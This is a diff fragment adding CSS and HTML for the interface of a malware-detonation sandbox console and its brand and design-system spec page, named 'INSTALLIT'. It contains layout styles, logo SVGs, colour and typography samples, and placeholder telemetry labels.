+  gap: 10px;
+  transition: background 110ms ease, border-color 110ms ease;
+}
+.proc-card:hover { background: var(--bg-3); border-color: var(--border-active); }
+.proc-card.selected {
+  background: var(--bg-3);
+  border-color: var(--cyan);
+  box-shadow: inset 0 0 0 1px rgba(56, 189, 248, 0.25);
+}
+.proc-card.risk-critical { border-left-color: var(--crimson); }
+.proc-card.risk-high { border-left-color: var(--high); }
+.proc-card.risk-medium { border-left-color: var(--amber); }
+.proc-card.risk-clean { border-left-color: var(--emerald); }
+
+.proc-inspector {
+  background: var(--bg-2);
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  overflow: hidden;
+  position: sticky;
+  top: 96px;
+}
+
+.kv-table {
+  width: 100%;
+  border-collapse: collapse;
+  font-size: 12px;
+}
+.kv-table td {
+  padding: 7px 10px;
+  border-bottom: 1px solid var(--border-subtle);
+  vertical-align: top;
+}
+.kv-table td:first-child {
+  width: 110px;
+  color: var(--text-muted);
+  font-size: 10px;
+  font-weight: 600;
+  text-transform: uppercase;
+  letter-spacing: 0.07em;
+}
+.kv-table tr:last-child td { border-bottom: none; }
+
+/* ==========================================================================
+   TAB 4: EGRESS & TLS INTERCEPT
+   ========================================================================== */
+.egress-metrics {
+  display: grid;
+  grid-template-columns: repeat(4, minmax(0, 1fr));
+  gap: 10px;
+  margin-bottom: 14px;
+}
+.metric-box {
+  background: var(--bg-2);
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  padding: 10px 12px;
+}
+.metric-val {
+  font-family: var(--font-display);
+  font-size: 18px;
+  font-weight: 700;
+  margin-top: 4px;
+  font-variant-numeric: tabular-nums;
+}
+.metric-val.cyan { color: var(--cyan); }
+.metric-val.amber { color: var(--amber); }
+.metric-val.emerald { color: var(--emerald); }
+.metric-val.crimson { color: var(--crimson); }
+
+.tactical-table-wrap {
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  overflow-x: auto;
+  background: var(--bg-0);
+}
+
+.tactical-table {
+  width: 100%;
+  border-collapse: collapse;
+  font-size: 12px;
+}
+.tactical-table th {
+  background: var(--bg-2);
+  color: var(--text-secondary);
+  font-size: 10px;
+  font-weight: 600;
+  text-transform: uppercase;
+  letter-spacing: 0.08em;
+  text-align: left;
+  padding: 8px 10px;
+  border-bottom: 1px solid var(--border-active);
+  white-space: nowrap;
+  cursor: pointer;
+  user-select: none;
+}
+.tactical-table th:hover { color: var(--text-primary); }
+.tactical-table td {
+  padding: 8px 10px;
+  border-bottom: 1px solid var(--border-subtle);
+  vertical-align: middle;
+}
+.tactical-table tbody tr.data-row:hover { background: var(--bg-2); cursor: pointer; }
+.tactical-table tbody tr.leaked-row { background: rgba(255, 46, 67, 0.06); }
+.tactical-table tbody tr.blocked-row { background: rgba(245, 158, 11, 0.05); }
+
+.expand-detail-cell {
+  background: #0A0D13;
+  padding: 12px 14px !important;
+  border-bottom: 1px solid var(--border-active) !important;
+}
+
+.http-grid {
+  display: grid;
+  grid-template-columns: 1fr 1fr;
+  gap: 12px;
+}
+.http-box {
+  background: var(--bg-0);
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  padding: 10px;
+  font-family: var(--font-mono);
+  font-size: 11px;
+  line-height: 1.5;
+  overflow-x: auto;
+  white-space: pre-wrap;
+  word-break: break-all;
+}
+.canary-leak-mark {
+  background: var(--crimson);
+  color: #FFFFFF;
+  padding: 1px 4px;
+  border-radius: 2px;
+  font-weight: 700;
+}
+
+/* ==========================================================================
+   TAB 5: OVERLAYFS UPPERDIR & DIFF VIEWER
+   ========================================================================== */
+.diff-box {
+  background: var(--bg-terminal);
+  border: 1px solid var(--border-active);
+  border-radius: var(--radius-xs);
+  overflow: hidden;
+  margin-top: 14px;
+}
+.diff-header {
+  background: var(--bg-2);
+  border-bottom: 1px solid var(--border-subtle);
+  padding: 8px 12px;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  font-family: var(--font-mono);
+  font-size: 11px;
+}
+.diff-lines {
+  font-family: var(--font-mono);
+  font-size: 11.5px;
+  line-height: 1.55;
+  overflow-x: auto;
+}
+.diff-line {
+  display: grid;
+  grid-template-columns: 44px 20px minmax(0, 1fr);
+  padding: 1px 8px;
+  white-space: pre;
+}
+.diff-line.ctx { color: var(--text-secondary); }
+.diff-line.hunk { background: rgba(56, 189, 248, 0.09); color: var(--cyan); }
+.diff-line.add { background: rgba(34, 197, 94, 0.10); color: #86EFAC; }
+.diff-line.add-danger { background: rgba(255, 46, 67, 0.14); color: #FDA4AF; }
+.diff-line.del { background: rgba(255, 46, 67, 0.10); color: #FCA5A5; }
+.diff-ln { color: var(--text-muted); user-select: none; }
+
+/* ==========================================================================
+   MODAL / DRAWER: DETONATE TARGET
+   ========================================================================== */
+.modal-backdrop {
+  position: fixed;
+  inset: 0;
+  background: rgba(4, 6, 9, 0.80);
+  backdrop-filter: blur(2px);
+  z-index: 120;
+  display: none;
+  align-items: center;
+  justify-content: center;
+  padding: 20px;
+}
+.modal-backdrop.open { display: flex; }
+
+.modal-window {
+  width: 100%;
+  max-width: 680px;
+  background: var(--bg-1);
+  border: 1px solid var(--border-strong);
+  border-top: 2px solid var(--crimson);
+  border-radius: var(--radius-xs);
+  box-shadow: 0 24px 60px rgba(0, 0, 0, 0.72);
+  overflow: hidden;
+}
+
+.modal-header {
+  padding: 14px 18px;
+  background: var(--bg-0);
+  border-bottom: 1px solid var(--border-subtle);
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+}
+
+.modal-body {
+  padding: 18px;
+  display: flex;
+  flex-direction: column;
+  gap: 14px;
+}
+
+.modal-footer {
+  padding: 12px 18px;
+  background: var(--bg-0);
+  border-top: 1px solid var(--border-subtle);
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  gap: 10px;
+}
+
+.dropzone {
+  border: 1px dashed var(--border-strong);
+  background: var(--bg-0);
+  border-radius: var(--radius-xs);
+  padding: 20px;
+  text-align: center;
+  cursor: pointer;
+  transition: border-color 120ms ease, background 120ms ease;
+}
+.dropzone:hover, .dropzone.dragover {
+  border-color: var(--cyan);
+  background: rgba(56, 189, 248, 0.05);
+}
+
+.preset-row {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 6px;
+}
+
+.sandbox-spec-grid {
+  display: grid;
+  grid-template-columns: repeat(4, minmax(0, 1fr));
+  gap: 8px;
+}
+.sandbox-spec-cell {
+  background: var(--bg-2);
+  border: 1px solid var(--border-subtle);
+  padding: 8px 10px;
+  border-radius: var(--radius-xs);
+}
+
+/* ==========================================================================
+   VIEW 2: BRAND & DESIGN SYSTEM SPEC
+   ========================================================================== */
+.spec-shell {
+  max-width: 1280px;
+  margin: 0 auto;
+  padding: 28px 24px 64px;
+  display: flex;
+  flex-direction: column;
+  gap: 32px;
+}
+
+.spec-hero {
+  background: var(--bg-1);
+  border: 1px solid var(--border-subtle);
+  border-left: 3px solid var(--crimson);
+  border-radius: var(--radius-xs);
+  padding: 24px 28px;
+  display: flex;
+  align-items: flex-end;
+  justify-content: space-between;
+  gap: 24px;
+  flex-wrap: wrap;
+}
+
+.spec-section {
+  display: flex;
+  flex-direction: column;
+  gap: 14px;
+}
+
+.spec-section-head {
+  display: flex;
+  align-items: baseline;
+  justify-content: space-between;
+  padding-bottom: 8px;
+  border-bottom: 1px solid var(--border-subtle);
+}
+
+.spec-section-title {
+  font-family: var(--font-display);
+  font-size: 16px;
+  font-weight: 700;
+  letter-spacing: 0.06em;
+  text-transform: uppercase;
+  margin: 0;
+  display: flex;
+  align-items: center;
+  gap: 10px;
+}
+.spec-num {
+  font-family: var(--font-mono);
+  font-size: 11px;
+  color: var(--crimson);
+}
+
+.brand-lockups-grid {
+  display: grid;
+  grid-template-columns: repeat(4, minmax(0, 1fr));
+  gap: 12px;
+}
+
+.lockup-tile {
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  overflow: hidden;
+  display: flex;
+  flex-direction: column;
+}
+.lockup-stage {
+  height: 124px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  padding: 18px;
+}
+.lockup-stage.dark { background: var(--bg-0); }
+.lockup-stage.panel { background: var(--bg-2); }
+.lockup-stage.light { background: #F1F5F9; color: #080A0E; }
+.lockup-stage.grid-bg {
+  background-color: var(--bg-0);
+  background-image:
+    linear-gradient(to right, rgba(56,189,248,0.09) 1px, transparent 1px),
+    linear-gradient(to bottom, rgba(56,189,248,0.09) 1px, transparent 1px);
+  background-size: 16px 16px;
+}
+.lockup-meta {
+  padding: 9px 12px;
+  background: var(--bg-1);
+  border-top: 1px solid var(--border-subtle);
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+}
+
+.swatch-grid {
+  display: grid;
+  grid-template-columns: repeat(6, minmax(0, 1fr));
+  gap: 10px;
+}
+
+.swatch-card {
+  background: var(--bg-1);
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  overflow: hidden;
+  cursor: pointer;
+  transition: border-color 120ms ease, transform 100ms ease;
+}
+.swatch-card:hover { border-color: var(--cyan); transform: translateY(-1px); }
+.swatch-color {
+  height: 54px;
+  border-bottom: 1px solid var(--border-subtle);
+  position: relative;
+}
+.swatch-copy-hint {
+  position: absolute;
+  right: 6px;
+  bottom: 5px;
+  font-family: var(--font-mono);
+  font-size: 9px;
+  padding: 1px 5px;
+  background: rgba(8, 10, 14, 0.78);
+  color: #F1F5F9;
+  border-radius: 2px;
+  opacity: 0;
+  transition: opacity 120ms ease;
+}
+.swatch-card:hover .swatch-copy-hint { opacity: 1; }
+.swatch-info { padding: 8px 10px; }
+
+.type-grid {
+  display: grid;
+  grid-template-columns: repeat(3, minmax(0, 1fr));
+  gap: 12px;
+}
+.type-card {
+  background: var(--bg-1);
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  padding: 16px;
+}
+
+.rules-grid {
+  display: grid;
+  grid-template-columns: repeat(2, minmax(0, 1fr));
+  gap: 12px;
+}
+.rule-card {
+  background: var(--bg-1);
+  border: 1px solid var(--border-subtle);
+  border-left: 2px solid var(--emerald);
+  border-radius: var(--radius-xs);
+  padding: 14px 16px;
+}
+.rule-card.dont { border-left-color: var(--crimson); }
+
+.kit-grid {
+  display: grid;
+  grid-template-columns: repeat(2, minmax(0, 1fr));
+  gap: 14px;
+}
+.kit-panel {
+  background: var(--bg-1);
+  border: 1px solid var(--border-subtle);
+  border-radius: var(--radius-xs);
+  padding: 16px;
+}
+
+/* Toast Notification */
+.toast {
+  position: fixed;
+  right: 18px;
+  bottom: 18px;
+  z-index: 200;
+  background: var(--bg-2);
+  border: 1px solid var(--cyan-border);
+  border-left: 3px solid var(--cyan);
+  color: var(--text-primary);
+  font-family: var(--font-mono);
+  font-size: 11px;
+  padding: 9px 14px;
+  border-radius: var(--radius-xs);
+  box-shadow: 0 12px 30px rgba(0, 0, 0, 0.55);
+  opacity: 0;
+  transform: translateY(8px);
+  pointer-events: none;
+  transition: opacity 150ms ease, transform 150ms ease;
+}
+.toast.show { opacity: 1; transform: translateY(0); }
+
+/* Responsive Adjustments */
+@media (max-width: 1180px) {
+  .checks-matrix { grid-template-columns: repeat(3, minmax(0, 1fr)); }
+  .summary-grid, .proc-layout { grid-template-columns: 1fr; }
+  .swatch-grid { grid-template-columns: repeat(3, minmax(0, 1fr)); }
+  .brand-lockups-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+}
+@media (max-width: 900px) {
+  .console-shell { grid-template-columns: 1fr; }
+  .mission-rail { position: static; height: auto; border-right: none; border-bottom: 1px solid var(--border-subtle); }
+  .verdict-banner { grid-template-columns: 1fr; }
+  .egress-metrics, .type-grid, .rules-grid, .kit-grid, .http-grid { grid-template-columns: 1fr; }
+}
+</style>
+</head>
+<body>
+
+<!-- ========================================================================
+     TOP TACTICAL CHROME BAR
+     ======================================================================== -->
+<header class="topbar">
+  <div class="brand-lockup">
+    <div class="brand-mark" aria-hidden="true">
+      <!-- Custom Falcon Tactical Angular Emblem -->
+      <svg width="24" height="24" viewBox="0 0 24 24" fill="none">
+        <path d="M2 4L12 1L22 4V12.5L12 23L2 12.5V4Z" stroke="#2A3546" stroke-width="1.25" fill="#080A0E"/>
+        <path d="M5 7L12 4.5L19 7L12 11.2L5 7Z" fill="#FF2E43"/>
+        <path d="M5.5 10.6L12 14.3L18.5 10.6L16.8 14.2L12 19.3L7.2 14.2L5.5 10.6Z" fill="#F1F5F9"/>
+      </svg>
+    </div>
+    <div class="brand-wordmark">
+      <span>INSTALLIT</span>
+      <span class="brand-domain">mowalker.ai</span>
+    </div>
+  </div>
+
+  <nav class="mode-switcher" role="tablist" aria-label="Workspace Mode">
+    <button class="mode-btn active" id="mode-console-btn" data-mode="console" role="tab" aria-selected="true">
+      <svg width="13" height="13" viewBox="0 0 16 16" fill="none"><path d="M2 3h12v10H2V3zm2 3l2.5 2L4 10m4 0h4" stroke="currentColor" stroke-width="1.5" stroke-linecap="square"/></svg>
+      Detonation Console
+    </button>
+    <button class="mode-btn" id="mode-spec-btn" data-mode="spec" role="tab" aria-selected="false">
+      <svg width="13" height="13" viewBox="0 0 16 16" fill="none"><path d="M2 2h5v5H2V2zm7 0h5v5H9V2zM2 9h5v5H2V9zm7 2.5h5M11.5 9v5" stroke="currentColor" stroke-width="1.5" stroke-linecap="square"/></svg>
+      Brand &amp; Design Spec
+    </button>
+  </nav>
+
+  <div class="topbar-right">
+    <div class="status-pill" id="sse-link-pill">
+      <span class="status-dot" id="sse-dot"></span>
+      <span id="sse-status-text">SSE: READY</span>
+    </div>
+    <div class="auth-badge" title="HTTP Basic Auth Authenticated Session">
+      <svg width="11" height="11" viewBox="0 0 16 16" fill="none"><path d="M4.5 7V5a3.5 3.5 0 017 0v2M3 7h10v7H3V7z" stroke="#8B9BB4" stroke-width="1.5"/></svg>
+      <span>BASIC: <strong>max</strong></span>
+    </div>
+    <a href="index.html" class="samples-link">← All Samples</a>
+  </div>
+</header>
+
+<!-- ========================================================================
+     MISSION-CONTROL HUD STRIP (CONSOLE VIEW)
+     ======================================================================== -->
+<div class="hud-strip" id="hud-strip" aria-label="MicroVM Runtime Telemetry HUD">
+  <div class="hud-cell">
+    <span class="hud-key">FIRECRACKER VM</span>
+    <span class="hud-val cyan" id="hud-vm-id">vm-fc-9a4f</span>
+  </div>
+  <div class="hud-cell">
+    <span class="hud-key">KERNEL</span>
+    <span class="hud-val" id="hud-kernel">6.8.0-firecracker</span>
+  </div>
+  <div class="hud-cell">
+    <span class="hud-key">OVERLAYFS</span>
+    <span class="hud-val" id="hud-overlay">UPPERDIR · DIFF READY</span>
+  </div>
+  <div class="hud-cell">
+    <span class="hud-key">EGRESS QUEUE</span>
+    <span class="hud-val" id="hud-egress">5 RPS · 180ms AVG</span>
+    <span class="rps-meter" id="hud-rps-meter" aria-hidden="true"></span>
+  </div>
+  <div class="hud-cell">
+    <span class="hud-key">CANARY TRIPWIRE</span>
+    <span class="tripwire-chip tripped" id="hud-canary">TRIPPED · 1 EXFIL</span>
+  </div>
+  <div class="hud-cell">
+    <span class="hud-key">SYSCALLS</span>
+    <span class="hud-val tabular" id="hud-syscalls">14,820</span>
+  </div>
+  <div class="hud-cell">
+    <span class="hud-key">ELAPSED</span>
+    <span class="hud-val cyan tabular" id="hud-elapsed">00:04.820</span>
+  </div>
+</div>
+
+<!-- ========================================================================
+     VIEW 1: INTERACTIVE DETONATION CONSOLE
+     ======================================================================== -->
+<main id="view-console" class="console-shell">
+  <!-- Left Mission Rail -->
+  <aside class="mission-rail" aria-label="Detonation History Rail">
+    <div class="rail-cta-wrap">
+      <button class="btn btn-primary btn-full" id="open-detonate-btn">
+        <svg width="13" height="13" viewBox="0 0 16 16" fill="none"><path d="M8 2v12M2 8h12" stroke="currentColor" stroke-width="2" stroke-linecap="square"/></svg>
+        Detonate Target
+      </button>
+    </div>
+
+    <div class="rail-header">
+      <span class="micro-label">Detonation History</span>
+      <span class="mono" style="font-size:10px; color:var(--text-muted);" id="history-count">3 RUNS</span>
+    </div>
+
+    <div class="rail-search">
+      <input type="text" id="history-filter" class="tactical-input mono" placeholder="Filter target, host, or run ID..." />
+    </div>
+
+    <div class="run-list" id="run-list">
+      <!-- Populated by JS -->
+    </div>
+
+    <div class="rail-footer">
+      <span>LOCAL STORE · BROWSER</span>
+      <button class="btn btn-ghost btn-sm" id="reset-history-btn" style="padding:2px 6px; font-size:9px;">RESET</button>
+    </div>
+  </aside>
+
+  <!-- Main Telemetry Workspace -->
+  <section class="workspace" aria-label="Forensic Telemetry Workspace">
+    <!-- Live SSE Replay Progress Banner -->
+    <div class="replay-banner" id="replay-banner">
+      <div style="display:flex; align-items:center; gap:10px;">
+        <span class="status-dot streaming"></span>
+        <div>
+          <div class="display" style="font-size:12px; font-weight:700; letter-spacing:0.06em; text-transform:uppercase; color:var(--cyan);">
+            LIVE SSE TELEMETRY STREAM · <span id="replay-event-type">run.started</span>
+          </div>
+          <div class="mono" style="font-size:11px; color:var(--text-secondary);" id="replay-event-desc">
+            Provisioning ephemeral Ubuntu 24.04 microVM...
+          </div>
+        </div>
+      </div>
+      <div style="display:flex; align-items:center; gap:12px;">
+        <div class="replay-progress-track"><div class="replay-progress-fill" id="replay-fill"></div></div>
+        <span class="mono tabular" style="font-size:11px; color:var(--cyan);" id="replay-seq">SEQ 0/0</span>
+        <button class="btn btn-secondary btn-sm" id="skip-replay-btn">Complete Now</button>
+      </div>
+    </div>
+
+    <!-- Top Threat Verdict Banner -->
+    <div class="verdict-banner" id="verdict-banner">
+      <div class="score-gauge">
+        <svg width="104" height="104" viewBox="0 0 104 104">
+          <circle cx="52" cy="52" r="44" fill="none" stroke="#1D2633" stroke-width="6"/>
+          <circle cx="52" cy="52" r="44" fill="none" id="score-ring-arc" stroke="#FF2E43" stroke-width="6" stroke-dasharray="276.46" stroke-dashoffset="16.5" stroke-linecap="butt"/>
+        </svg>
+        <div class="score-gauge-center">
+          <div class="score-num" id="verdict-score">94</div>
+          <div class="score-denom">/ 100 RISK</div>
+        </div>
+      </div>
+
+      <div class="verdict-main">
+        <div class="verdict-top-row">
+          <span class="verdict-pill MALICIOUS" id="verdict-pill">MALICIOUS</span>
+          <span class="run-id-tag" id="verdict-run-id">run_01JFDV94A2 · ubuntu-24.04-sandbox · EXIT 0</span>
+        </div>
+
+        <div class="cmd-box">
+          <div class="cmd-text"><span class="cmd-prompt">$</span><span id="verdict-cmd"></span></div>
+          <button class="btn btn-ghost btn-sm" id="copy-cmd-btn">COPY</button>
+        </div>
+
+        <p class="verdict-summary" id="verdict-summary"></p>
+
+        <div class="mitre-row" id="verdict-mitre"></div>
+      </div>
+
+      <div class="verdict-actions">
+        <button class="btn btn-cyan" id="replay-active-btn">
+          <svg width="12" height="12" viewBox="0 0 16 16" fill="none"><path d="M3 2.5l10 5.5-10 5.5V2.5z" fill="currentColor"/></svg>
+          Replay Live SSE
+        </button>
+        <button class="btn btn-secondary" id="export-json-btn">
+          <svg width="12" height="12" viewBox="0 0 16 16" fill="none"><path d="M8 2v8m0 0l-3-3m3 3l3-3M2 13h12" stroke="currentColor" stroke-width="1.5" stroke-linecap="square"/></svg>
+          Export Report
+        </button>
+      </div>
+    </div>
+
+    <!-- 6 Special Check Matrix Tiles -->
+    <div class="checks-matrix" id="checks-matrix" aria-label="Special Detonation Checks">
+      <!-- Populated by JS -->
+    </div>
+
+    <!-- Interactive Forensic Tabs Panel -->
+    <div class="forensic-panel">
+      <div class="tab-bar" role="tablist" id="forensic-tabs">
+        <button class="tab-btn active" data-tab="summary" role="tab">
+          Threat Summary &amp; IOCs <span class="tab-count crit" id="tc-summary">0</span>
+        </button>
+        <button class="tab-btn" data-tab="pty" role="tab">
+          PTY Stream <span class="tab-count" id="tc-pty">0</span>
+        </button>
+        <button class="tab-btn" data-tab="process" role="tab">
+          Process Graph <span class="tab-count" id="tc-process">0</span>
+        </button>
+        <button class="tab-btn" data-tab="network" role="tab">
+          Egress &amp; TLS Intercept <span class="tab-count" id="tc-network">0</span>
+        </button>
+        <button class="tab-btn" data-tab="fs" role="tab">
+          OverlayFS Upperdir <span class="tab-count" id="tc-fs">0</span>
+        </button>
+        <button class="tab-btn" data-tab="syscall" role="tab">
+          Syscall &amp; File Trace <span class="tab-count" id="tc-syscall">0</span>
+        </button>
+      </div>
+
+      <div class="tab-content" id="tab-content">
+        <!-- Rendered dynamically by JS -->
+      </div>
+    </div>
+  </section>
+</main>
+
+<!-- ========================================================================
+     VIEW 2: BRAND & DESIGN SYSTEM SPEC
+     ======================================================================== -->
+<section id="view-spec" class="spec-shell" style="display:none;" aria-label="Falcon Tactical Brand and Design System Specification">
+  <!-- Hero -->
+  <div class="spec-hero">
+    <div>
+      <div class="micro-label" style="color:var(--crimson); margin-bottom:6px;">DESIGN SYSTEM SPECIFICATION // SAMPLE B</div>
+      <h1 class="display" style="margin:0 0 8px; font-size:28px; font-weight:700; letter-spacing:0.02em;">
+        FALCON TACTICAL — <span style="color:var(--text-secondary); font-weight:500;">installit.mowalker.ai</span>
+      </h1>
+      <p style="margin:0; max-width:680px; color:var(--text-secondary); font-size:13.5px;">
+        Forensic detonation console design language engineered for high-density threat triage. Modeled on enterprise EDR &amp; sandbox detonation workstations: layered obsidian surfaces, 1px hairline telemetry grids, tabular monospace precision, and crimson reserved exclusively for confirmed threat signal and primary detonation actions.
+      </p>
+    </div>
+    <div style="display:flex; flex-direction:column; align-items:flex-end; gap:6px;">
+      <span class="sev-badge telemetry">SYSTEM v2.4 · DARK-FIRST</span>
+      <span class="mono" style="font-size:11px; color:var(--text-muted);">WCAG AA+ CONTRAST VERIFIED</span>
+    </div>
+  </div>
+
+  <!-- 01. Brand Identity -->
+  <div class="spec-section">
+    <div class="spec-section-head">
+      <h2 class="spec-section-title"><span class="spec-num">01</span> Brand Identity &amp; Mark Geometry</h2>
+      <span class="micro-label">FORENSIC DETONATION CONSOLE</span>
+    </div>
+
+    <div class="brand-lockups-grid">
+      <div class="lockup-tile">
+        <div class="lockup-stage dark">
+          <div style="display:flex; align-items:center; gap:12px;">
+            <svg width="34" height="34" viewBox="0 0 24 24" fill="none">
+              <path d="M2 4L12 1L22 4V12.5L12 23L2 12.5V4Z" stroke="#2A3546" stroke-width="1.2" fill="#0E1218"/>
+              <path d="M5 7L12 4.5L19 7L12 11.2L5 7Z" fill="#FF2E43"/>
+              <path d="M5.5 10.6L12 14.3L18.5 10.6L16.8 14.2L12 19.3L7.2 14.2L5.5 10.6Z" fill="#F1F5F9"/>
+            </svg>
+            <div>
+              <div class="display" style="font-size:18px; font-weight:700; letter-spacing:0.15em;">INSTALLIT</div>
+              <div class="mono" style="font-size:10px; color:var(--text-secondary);">mowalker.ai</div>
+            </div>
+          </div>
+        </div>
+        <div class="lockup-meta">
+          <span class="micro-label">Primary Crimson</span>
+          <span class="mono" style="font-size:10px; color:var(--text-muted);">ON #080A0E</span>
+        </div>
+      </div>
+
+      <div class="lockup-tile">
+        <div class="lockup-stage panel">
+          <div style="display:flex; align-items:center; gap:12px;">
+            <svg width="34" height="34" viewBox="0 0 24 24" fill="none">
+              <path d="M2 4L12 1L22 4V12.5L12 23L2 12.5V4Z" stroke="#5A6A82" stroke-width="1.2" fill="none"/>
+              <path d="M5 7L12 4.5L19 7L12 11.2L5 7Z" fill="#F1F5F9"/>
+              <path d="M5.5 10.6L12 14.3L18.5 10.6L16.8 14.2L12 19.3L7.2 14.2L5.5 10.6Z" fill="#8B9BB4"/>
+            </svg>
+            <div>
+              <div class="display" style="font-size:18px; font-weight:700; letter-spacing:0.15em;">INSTALLIT</div>
+              <div class="mono" style="font-size:10px; color:var(--text-secondary);">MONO CHALK</div>
+            </div>
+          </div>
+        </div>
+        <div class="lockup-meta">
+          <span class="micro-label">Monochrome Dark</span>
+          <span class="mono" style="font-size:10px; color:var(--text-muted);">REPORTS / CLI</span>
+        </div>
+      </div>
+
+      <div class="lockup-tile">
+        <div class="lockup-stage light">
+          <div style="display:flex; align-items:center; gap:12px;">
+            <svg width="34" height="34" viewBox="0 0 24 24" fill="none">
+              <path d="M2 4L12 1L22 4V12.5L12 23L2 12.5V4Z" stroke="#CBD5E1" stroke-width="1.2" fill="#FFFFFF"/>
+              <path d="M5 7L12 4.5L19 7L12 11.2L5 7Z" fill="#E01E37"/>
+              <path d="M5.5 10.6L12 14.3L18.5 10.6L16.8 14.2L12 19.3L7.2 14.2L5.5 10.6Z" fill="#080A0E"/>
+            </svg>
+            <div>
+              <div class="display" style="font-size:18px; font-weight:700; letter-spacing:0.15em; color:#080A0E;">INSTALLIT</div>
+              <div class="mono" style="font-size:10px; color:#475569;">mowalker.ai</div>
+            </div>
+          </div>
+        </div>
+        <div class="lockup-meta">
+          <span class="micro-label">Inverted Print</span>
+          <span class="mono" style="font-size:10px; color:var(--text-muted);">PDF EXPORT</span>
+        </div>
+      </div>
+
+      <div class="lockup-tile">
+        <div class="lockup-stage grid-bg">
+          <svg width="84" height="84" viewBox="0 0 24 24" fill="none">
+            <line x1="12" y1="0" x2="12" y2="24" stroke="rgba(56,189,248,0.35)" stroke-width="0.25" stroke-dasharray="1 1"/>
+            <line x1="0" y1="12" x2="24" y2="12" stroke="rgba(56,189,248,0.35)" stroke-width="0.25" stroke-dasharray="1 1"/>
+            <rect x="2" y="1" width="20" height="22" stroke="rgba(56,189,248,0.4)" stroke-width="0.25"/>
+            <path d="M2 4L12 1L22 4V12.5L12 23L2 12.5V4Z" stroke="#38BDF8" stroke-width="0.6" fill="rgba(56,189,248,0.06)"/>
+            <path d="M5 7L12 4.5L19 7L12 11.2L5 7Z" fill="rgba(255,46,67,0.85)" stroke="#FF2E43" stroke-width="0.3"/>
+            <path d="M5.5 10.6L12 14.3L18.5 10.6L16.8 14.2L12 19.3L7.2 14.2L5.5 10.6Z" fill="rgba(241,245,249,0.85)"/>
+          </svg>
+        </div>
+        <div class="lockup-meta">
+          <span class="micro-label">24×24 Grid Geometry</span>
+          <span class="mono" style="font-size:10px; color:var(--cyan);">SHIELD + CHEVRON</span>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 02. Color Architecture -->
+  <div class="spec-section">
+    <div class="spec-section-head">
+      <h2 class="spec-section-title"><span class="spec-num">02</span> Color Architecture &amp; Severity Scale</h2>
+      <span class="micro-label">CLICK ANY SWATCH TO COPY CSS TOKEN</span>
+    </div>
+
+    <div class="micro-label">Surface Elevation Ladder &amp; Hairline Borders</div>
+    <div class="swatch-grid" id="spec-surfaces"></div>
+
+    <div class="micro-label" style="margin-top:8px;">Semantic Threat Severity &amp; Live Instrumentation</div>
+    <div class="swatch-grid" id="spec-semantics"></div>
+  </div>
+
+  <!-- 03. Typography System -->
+  <div class="spec-section">
+    <div class="spec-section-head">
+      <h2 class="spec-section-title"><span class="spec-num">03</span> Typography System</h2>
+      <span class="micro-label">TABULAR NUMERALS · 0.08EM MICRO-TRACKING</span>
+    </div>
+
+    <div class="type-grid">
+      <div class="type-card">
+        <div class="micro-label" style="color:var(--crimson); margin-bottom:10px;">DISPLAY &amp; NUMERIC CALLOUTS</div>
+        <div class="display" style="font-size:26px; font-weight:700; margin-bottom:4px;">Space Grotesk</div>
+        <div class="display tabular" style="font-size:32px; font-weight:700; color:var(--crimson); letter-spacing:-0.02em; margin-bottom:10px;">94 / 100 · MALICIOUS</div>
+        <p style="margin:0; font-size:12px; color:var(--text-secondary);">Used for tracked uppercase section headings, risk score callouts, verdict banners, and primary tactical buttons. Geometric ink-traps pair natively with sharp 2px geometry.</p>
+      </div>
+
+      <div class="type-card">
+        <div class="micro-label" style="color:var(--cyan); margin-bottom:10px;">DENSE INTERFACE LABELS</div>
+        <div style="font-size:26px; font-weight:600; margin-bottom:6px;">Inter</div>
+        <div class="micro-label" style="margin-bottom:8px; color:var(--text-primary);">CANARY TRIPWIRE · EGRESS CHOKEPOINT</div>
+        <p style="margin:0; font-size:12px; color:var(--text-secondary);">Engineered for legible 11px–13px analyst copy, dense forensic tables, filter bars, and uppercase micro-labels set at <code class="mono" style="color:var(--cyan);">10px / 0.08em</code> tracking.</p>
+      </div>
+
+      <div class="type-card">
+        <div class="micro-label" style="color:var(--emerald); margin-bottom:10px;">TELEMETRY &amp; EVIDENCE</div>
+        <div class="mono" style="font-size:22px; font-weight:600; margin-bottom:6px;">JetBrains Mono</div>
+        <div class="mono tabular" style="font-size:11.5px; color:#CBD5E1; background:var(--bg-0); padding:6px 8px; border:1px solid var(--border-subtle); margin-bottom:8px;">
+          sha256:8f4e2a9c... · 198.51.100.42:443<br/>
+          execve("/usr/bin/curl", ["-fsSL"])
+        </div>
+        <p style="margin:0; font-size:12px; color:var(--text-secondary);">Mandatory for shell commands, PIDs, syscalls, SHA-256 hashes, IP/ports, unified diffs, and tabular timestamps.</p>
+      </div>
+    </div>
+  </div>
+
+  <!-- 04. Style Rules -->
+  <div class="spec-section">
+    <div class="spec-section-head">
+      <h2 class="spec-section-title"><span class="spec-num">04</span> Geometry &amp; Tactical Restraint Rules</h2>
+      <span class="micro-label">ENTERPRISE EDR ERGONOMICS</span>
+    </div>
+
+    <div class="rules-grid">
+      <div class="rule-card">
+        <div class="micro-label" style="color:var(--emerald); margin-bottom:8px;">DO — PRECISION TELEMETRY HIERARCHY</div>
+        <ul style="margin:0; padding-left:18px; color:var(--text-secondary); display:flex; flex-direction:column; gap:6px; font-size:12.5px;">
+          <li>Use crisp <strong style="color:var(--text-primary);">2px–4px radii</strong> and 1px hairline borders (<code class="mono">#1D2633</code>) to frame dense panes without visual clutter.</li>
+          <li>Apply <strong style="color:var(--text-primary);">2px–3px left-accent severity strips</strong> on alert cards, history items, and check tiles for instant peripheral scanning.</li>
